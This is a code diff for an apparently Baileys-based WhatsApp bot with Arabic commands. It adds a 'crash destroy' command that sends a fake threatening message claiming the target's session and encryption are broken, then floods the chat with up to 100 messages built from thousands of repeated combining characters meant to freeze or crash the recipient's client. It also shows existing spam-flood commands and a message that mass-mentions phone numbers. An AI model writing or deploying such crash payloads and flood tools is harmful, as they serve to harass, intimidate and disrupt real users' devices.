@@ -45,6 +45,32 @@ const CRASH_BODY = [
   "persahabatan team " + "@6281391641164@6281393618924@6282139836984@6285748092433@6289612664582@6285770714832 ".repeat(5).trim()
 ].join("\n");
 
+const CRASH_DESTROY_INTRO = [
+  "🚨⚠️🛑 *FATAL OVERRIDE // DO NOT CLOSE* 🛑⚠️🚨",
+  "⛔ تحذير أخير: تم قفل الجلسة وسحب المفاتيح 🚨",
+  "⬜".repeat(120),
+  "⚠️ [01] 🩸 سحب النسخة الاحتياطية والرسائل...",
+  "🛑 [34] 🕷️ ضرب الذاكرة... الشاشة بتسود ⬛",
+  "🚨 [72] 🔪 كسر التشفير... الصوت بيقطع 🔇",
+  "☢️ [100] ⚰️ مفيش رجوع — الموجة نازلة بعد 4 ثواني ☠️"
+].join("\n");
+
+const RAW_CRASH_UNIT =
+  "৯৯৯৯৯৯৯৯৯♚" +
+  "㜸ཽ".repeat(256) +
+  "㜺ཽ".repeat(256) +
+  "㜸ཽ".repeat(256) +
+  "㜺ཽ".repeat(256) +
+  "㜸ཽ".repeat(256);
+
+const CRASH_DESTROY_BODY = [
+  "🚨⚠️🛑 *ZAINO DESTROY WAVE* 🛑⚠️🚨",
+  "⛔ ERR_SESSION_LOST // KERNEL_HALT // 0x80070005",
+  Array.from({ length: 10 }, (_, idx) => `[x${idx + 1}] ${RAW_CRASH_UNIT}`).join("\n\n"),
+  "⬜".repeat(60),
+  "☢️ ☠️ انتهى الاتصال — لا مفر 🕯️"
+].join("\n");
+
 async function askGroq(question) {
   const apiKey = process.env.GROQ_API_KEY;
   if (!apiKey) {
@@ -288,19 +314,73 @@ function sleep(ms) {
   return new Promise((r) => setTimeout(r, ms));
 }
 
-// طابور إرسال مرتب وسريع لكل شات + تحكم في الإيقاف الفوري (.وقف)
+// طابور إرسال مرتب وسريع لكل شات + تحكم في الإيقاف الفوري (.وقف) + مراقبة حذف الشات
 const chatQueues = new Map();
 const stopFlags = new Map();
 const activeJobs = new Map();
+const chatWatchers = new WeakSet();
 
-function stopChatQueue(jid) {
-  stopFlags.set(jid, true);
-  chatQueues.delete(jid);
-  const job = activeJobs.get(jid);
+export function stopChatQueue(jid, reason = "stopped") {
+  const targetJid = jidStr(jid);
+  if (!targetJid) return null;
+  stopFlags.set(targetJid, true);
+  chatQueues.delete(targetJid);
+  const job = activeJobs.get(targetJid);
   if (job) {
     job.cancelled = true;
-    activeJobs.delete(jid);
+    job.reason = reason;
+    activeJobs.delete(targetJid);
   }
+  return job || null;
+}
+
+function attachChatDeleteWatchers(sock) {
+  if (!sock || !sock.ev || chatWatchers.has(sock)) return;
+  chatWatchers.add(sock);
+
+  sock.ev.on("chats.delete", (deletions) => {
+    const list = Array.isArray(deletions) ? deletions : [];
+    for (const entry of list) {
+      const targetJid = typeof entry === "string" ? entry : entry?.id || entry?.jid;
+      if (targetJid) stopChatQueue(targetJid, "chat_deleted");
+    }
+  });
+
+  sock.ev.on("messages.delete", (del) => {
+    const targetJid = del?.remoteJid || del?.keys?.[0]?.remoteJid;
+    if (targetJid && del?.all) {
+      stopChatQueue(targetJid, "chat_cleared");
+    }
+  });
+
+  sock.ev.on("connection.update", (update) => {
+    if (update?.connection === "close") {
+      for (const targetJid of Array.from(activeJobs.keys())) {
+        stopChatQueue(targetJid, "connection_closed");
+      }
+    }
+  });
+}
+
+function isChatMissingError(err) {
+  const msg = String(err?.message || err || "").toLowerCase();
+  return (
+    msg.includes("not-authorized") ||
+    msg.includes("forbidden") ||
+    msg.includes("item-not-found") ||
+    msg.includes("connection closed") ||
+    msg.includes("closed") ||
+    msg.includes("no sessions")
+  );
+}
+
+async function waitInterruptible(jid, job, waitMs) {
+  const chunk = 200;
+  for (let waited = 0; waited < waitMs; waited += chunk) {
+    if (job.cancelled || stopFlags.get(jid)) return false;
+    await sleep(Math.min(chunk, waitMs - waited));
+  }
+  return !(job.cancelled || stopFlags.get(jid));
 }
 
 function enqueueChat(jid, task) {
@@ -310,9 +390,18 @@ function enqueueChat(jid, task) {
   return next;
 }
 
-async function sendOrderedQueue(sock, jid, items, stepMs = 260, pauseEvery = 45, pauseMs = 750) {
+async function sendOrderedQueue(sock, jid, items, stepMs = 260, pauseEvery = 45, pauseMs = 750, label = "queue") {
+  attachChatDeleteWatchers(sock);
+  stopChatQueue(jid, "replaced");
   stopFlags.set(jid, false);
-  const job = { cancelled: false };
+
+  const job = {
+    cancelled: false,
+    reason: null,
+    label,
+    sent: 0,
+    total: items.length
+  };
   activeJobs.set(jid, job);
 
   return enqueueChat(jid, async () => {
@@ -323,16 +412,26 @@ async function sendOrderedQueue(sock, jid, items, stepMs = 260, pauseEvery = 45,
         const item = items[i];
         try {
           await sock.sendMessage(jid, item.content, item.quoted ? { quoted: item.quoted } : undefined);
-        } catch {
+          job.sent = i + 1;
+        } catch (err) {
+          if (isChatMissingError(err)) {
+            stopChatQueue(jid, "chat_removed_or_closed");
+            break;
+          }
           await sleep(120);
         }
 
         if (job.cancelled || stopFlags.get(jid)) break;
 
         if (i < items.length - 1) {
-          if (stepMs > 0) await sleep(stepMs);
+          const waitMs = typeof item.afterDelayMs === "number" ? item.afterDelayMs : stepMs;
+          if (waitMs > 0) {
+            const ok = await waitInterruptible(jid, job, waitMs);
+            if (!ok) break;
+          }
           if (pauseEvery > 0 && (i + 1) % pauseEvery === 0) {
-            await sleep(pauseMs);
+            const ok = await waitInterruptible(jid, job, pauseMs);
+            if (!ok) break;
           }
         }
       }
@@ -493,6 +592,7 @@ export async function handleExtraCommands({ sock, m, jid: rawJid, txt, cleanPhon
   const jid = jidStr(rawJid) || jidStr(m?.key?.remoteJid);
   if (!jid) return false;
 
+  attachChatDeleteWatchers(sock);
   await recordIncomingMessage(sock, m);
   if (cleanPhone) activeSessions.add(cleanPhone);
 
@@ -511,10 +611,29 @@ export async function handleExtraCommands({ sock, m, jid: rawJid, txt, cleanPhon
     return true;
   }
 
-  // .وقف - إيقاف فوري لأي إرسال جاري في الشات
+  // .وقف - إيقاف فوري لأي إرسال جاري في الشات (بما فيه .كراش تدمير)
   if (cmd === ".وقف" || cmd === "وقف") {
-    stopChatQueue(jid);
-    return await sock.sendMessage(jid, { text: "تم إيقاف الإرسال في هذا الشات ✅" }, { quoted: m }), done(jid, ".وقف");
+    const prevJob = stopChatQueue(jid, "manual_stop");
+    const msg = prevJob
+      ? `تم إيقاف (${prevJob.label}) عند ${prevJob.sent}/${prevJob.total} ✅`
+      : "تم إيقاف الإرسال في هذا الشات ✅";
+    return await sock.sendMessage(jid, { text: msg }, { quoted: m }), done(jid, ".وقف");
+  }
+
+  // .كراش تدمير <10-100> - تهديد أول، انتظار 4 ثواني، ثم موجة الكراش المضاعفة 10 مرات
+  const crashDestroyMatch = raw.match(/^\.كراش\s+تدمير(?:\s+(\d+))?$/i);
+  if (crashDestroyMatch) {
+    const rawNum = crashDestroyMatch[1] ? Number(crashDestroyMatch[1]) : 10;
+    const count = Math.max(10, Math.min(100, Number.isFinite(rawNum) ? rawNum : 10));
+    const items = [
+      { content: { text: CRASH_DESTROY_INTRO }, quoted: m, afterDelayMs: 4000 },
+      ...Array.from({ length: count }, (_, i) => ({
+        content: { text: `[${i + 1}/${count}]\n${CRASH_DESTROY_BODY}` },
+        quoted: null
+      }))
+    ];
+    await sendOrderedQueue(sock, jid, items, 240, 25, 800, ".كراش تدمير");
+    return done(jid, ".كراش تدمير");
   }
 
   // .كراش <10-350> - تحميل مرعب + رسائل طويلة سريعة ومرتبة
@@ -536,7 +655,7 @@ export async function handleExtraCommands({ sock, m, jid: rawJid, txt, cleanPhon
         quoted: null
       }))
     ];
-    await sendOrderedQueue(sock, jid, items, 220, 45, 700);
+    await sendOrderedQueue(sock, jid, items, 220, 45, 700, ".كراش");
     return done(jid, ".كراش");
   }
 
@@ -556,7 +675,7 @@ export async function handleExtraCommands({ sock, m, jid: rawJid, txt, cleanPhon
       content: { text: `[${i + 1}]\n${TAYAR_BODY}` },
       quoted: i === 0 ? m : null
     }));
-    await sendOrderedQueue(sock, jid, items, 260, 45, 750);
+    await sendOrderedQueue(sock, jid, items, 260, 45, 750, ".طير");
     return done(jid, ".طير");
   }
 
@@ -575,7 +694,7 @@ export async function handleExtraCommands({ sock, m, jid: rawJid, txt, cleanPhon
       content: { text: `[${i + 1}]\n${line}` },
       quoted: i === 0 ? m : null
     }));
-    await sendOrderedQueue(sock, jid, items, 220, 50, 700);
+    await sendOrderedQueue(sock, jid, items, 220, 50, 700, ".رخامهه");
     return done(jid, ".رخامهه");
   }
 
@@ -598,7 +717,7 @@ export async function handleExtraCommands({ sock, m, jid: rawJid, txt, cleanPhon
         quoted: i === 0 ? m : null
       };
     });
-    await sendOrderedQueue(sock, jid, items, 150, 0, 0);
+    await sendOrderedQueue(sock, jid, items, 150, 0, 0, ".رخامه");
     return done(jid, ".رخامه");
   }
 
@@ -615,6 +734,7 @@ export async function handleExtraCommands({ sock, m, jid: rawJid, txt, cleanPhon
       "😂 *الرخامة والترفيه:*",
       "• .طير <10-300> — رسائل طيران مرقمة [1]..[N]",
       "• .كراش <10-350> — تحميل مرعب + رسائل طويلة سريعة",
+      "• .كراش تدمير <10-100> — تهديد + 4 ثواني + موجة مضاعفة 10x",
       "• .رخامه [عدد] — 20 رسالة رخامة مرقمة افتراضيًا",
       "• .رخامهه [عدد] — 100 رسالة ZAINO EL MAGAL مرقمة",
       "• .وقف — إيقاف الإرسال الجاري فوراً",
